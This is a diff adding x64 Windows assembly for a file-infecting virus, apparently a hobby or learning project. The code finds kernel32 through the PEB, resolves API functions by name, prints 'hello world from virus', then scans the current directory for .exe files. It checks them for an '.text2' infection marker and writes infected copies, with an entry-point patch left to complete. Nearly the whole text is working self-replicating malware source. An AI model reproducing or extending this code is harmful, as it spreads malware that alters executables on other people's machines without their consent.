+.infect_all_cwd_file_len_leq_4_and_not_dot_exe:
+	lea    rdx,[rbp-0x60]
+	mov    rax,qword [rbp+0xe8]
+	mov    rcx,rax
+	mov    rax,[find_next_file_a]
+	call   rax
+	test   eax,eax
+	jne    .infect_all_cwd_next_file
+	mov    rax,qword [rbp+0xe8]
+	mov    rcx,rax
+	mov    rax,[find_close]
+	call   rax
+	nop
+	add    rsp,0x170
+	pop    rbp
+	ret
+
+main:
+mov rax, [gs:0x60] ; peb
+mov rax, [rax + 0x18] ; LoaderData
+mov rax, [rax + 0x20] ; InMemoryOrderModuleList
+mov rax, [rax] ; ntdll.dll module data
+mov rax, [rax] ; kernel32.dll module data
+mov rax, [rax + 0x20] ; kernel32.dll
+mov [kernel32], rax
+
+mov ebx, [rax + 0x3C] ; dos header e_lfanew
+add rbx, rax ; nt header
+add rbx, 0x18 ; optional header
+add rbx, 0x70 ; export directory info
+; could be lea but it's nice showing steps
+mov ebx, [rbx] ; rva export directory
+add rbx, rax ; export directory
+mov [export_directory], rbx
+
+mov rcx, rbx
+add rcx, 0x20 ; ExportDirectory.AddressOfNames
+mov ecx, dword [rcx] ; rva
+add rcx, rax ; va
+mov [address_of_name], rcx
+mov rcx, rbx
+add rcx, 0x1C ; ExportDirectory.AddressOfFunction
+mov ecx, dword [rcx] ; rva
+add rcx, rax ; va
+mov [address_of_function], rcx
+mov rcx, rbx
+add rcx, 0x18
+mov ecx, dword [rcx]
+mov dword [number_of_name], ecx
+
+lea rcx, [get_std_handle_str]
+call find_func
+mov [get_std_handle], rax
+lea rcx, [write_file_str]
+call find_func
+mov [write_file], rax
+lea rcx, [read_file_str]
+call find_func
+mov [read_file], rax
+lea rcx, [create_file_a_str]
+call find_func
+mov [create_file_a], rax
+lea rcx, [find_first_file_a_str]
+call find_func
+mov [find_first_file_a], rax
+lea rcx, [find_next_file_a_str]
+call find_func
+mov [find_next_file_a], rax
+lea rcx, [find_close_str]
+call find_func
+mov [find_close], rax
+lea rcx, [close_handle_str]
+call find_func
+mov [close_handle], rax
+lea rcx, [set_file_pointer_ex_str]
+call find_func
+mov [set_file_pointer_ex], rax
+lea rcx, [replace_file_a_str]
+call find_func
+mov [replace_file_a], rax
+
+sub rsp, 32
+mov rax, [get_std_handle]
+mov rcx, -11
+call rax
+add rsp, 32
+mov [stdout_handle], rax
+
+sub rsp, 40
+
+lea rcx, [hello_world]
+call my_println
+
+call infect_all_cwd
+
+add rsp, 40
+
+nop
+nop
+nop
+nop
+nop
+nop
+nop
+nop
+
+jmp final
+
+kernel32: dq 0xffffffffffffffff
+export_directory: dq 0xffffffffffffffff
+address_of_name: dq 0xffffffffffffffff
+address_of_function: dq 0xffffffffffffffff
+number_of_name: dq 0xffffffffffffffff
+
+i: dq 0x0
+
+create_file_a_str: db "CreateFileA", 0
+write_file_str: db "WriteFile", 0
+read_file_str: db "ReadFile", 0
+get_std_handle_str: db "GetStdHandle", 0
+find_first_file_a_str: db "FindFirstFileA", 0
+find_next_file_a_str: db "FindNextFileA", 0
+find_close_str: db "FindClose", 0
+close_handle_str: db "CloseHandle", 0
+set_file_pointer_ex_str: db "SetFilePointerEx", 0
+replace_file_a_str: db "ReplaceFileA", 0
+hello_world: db "hello world from virus", 0
+dot_exe: db ".exe", 0
+star_str: db "*", 0
+found_exe_text: db "found .exe: ", 0
+dash_infect_exe_text: db "-infect.exe", 0
+; ok_open_read_file_text: db "ok open file to read", 0
+; ok_dos_signature_text: db "ok dos signature", 0
+; not_ok_dos_signature_text: db "not ok dos signature", 0
+; ok_nt_signature_text: db "ok nt signature", 0
+; not_ok_nt_signature_text: db "not ok nt signature", 0
+dot_text2_text: db ".text2", 0
+already_infected_text: db "already infected ", 0
+
+create_file_a: dq 0xffffffffffffffff
+write_file: dq 0xffffffffffffffff
+read_file: dq 0xffffffffffffffff
+get_std_handle: dq 0xffffffffffffffff
+stdout_handle: dq 0xffffffffffffffff
+find_first_file_a: dq 0xffffffffffffffff
+find_next_file_a: dq 0xffffffffffffffff
+find_close: dq 0xffffffffffffffff
+close_handle: dq 0xffffffffffffffff
+set_file_pointer_ex: dq 0xffffffffffffffff
+replace_file_a: dq 0xffffffffffffffff
+
+code_size = final - start
+code_size_final: dd code_size
+
+final: ; we are supposed to patch this with jmp 'original_entry_point' in code
